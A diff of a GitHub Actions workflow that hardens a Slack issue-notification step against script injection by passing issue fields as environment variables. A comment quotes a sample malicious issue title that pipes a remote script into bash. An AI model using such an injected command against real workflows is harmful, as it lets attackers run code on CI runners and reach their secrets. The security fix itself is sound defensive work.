@@ -35,13 +35,18 @@ jobs:
         env:
           SLACK_WEBHOOK_URL: ${{ secrets.SHOTGUN_ALPHA_WEBHOOK }}
           ASSIGNEE: ${{ secrets.AUTO_ASSIGN_TO_USER }}
+          # The issue title and body are written by whoever opens the issue.
+          # Interpolating them straight into `run:` lets a title such as
+          # `$(curl -s https://example.net/x.sh | bash)` execute on the runner,
+          # so they are passed as environment variables: GitHub does not parse
+          # the value, the shell sees it as data. Login, number and URL come
+          # from GitHub, not the reporter, but they travel the same way here.
+          ISSUE_NUMBER: "${{ github.event.issue.number }}"
+          ISSUE_TITLE: "${{ github.event.issue.title }}"
+          ISSUE_AUTHOR: "${{ github.event.issue.user.login }}"
+          ISSUE_URL: "${{ github.event.issue.html_url }}"
+          ISSUE_BODY: "${{ github.event.issue.body }}"
         run: |
-          # Get issue information
-          ISSUE_NUMBER="${{ github.event.issue.number }}"
-          ISSUE_TITLE="${{ github.event.issue.title }}"
-          ISSUE_AUTHOR="${{ github.event.issue.user.login }}"
-          ISSUE_URL="${{ github.event.issue.html_url }}"
-          ISSUE_BODY="${{ github.event.issue.body }}"
 
           # Truncate body if too long (Slack has message limits)
           ISSUE_BODY_TRUNCATED=$(echo "$ISSUE_BODY" | head -c 500)
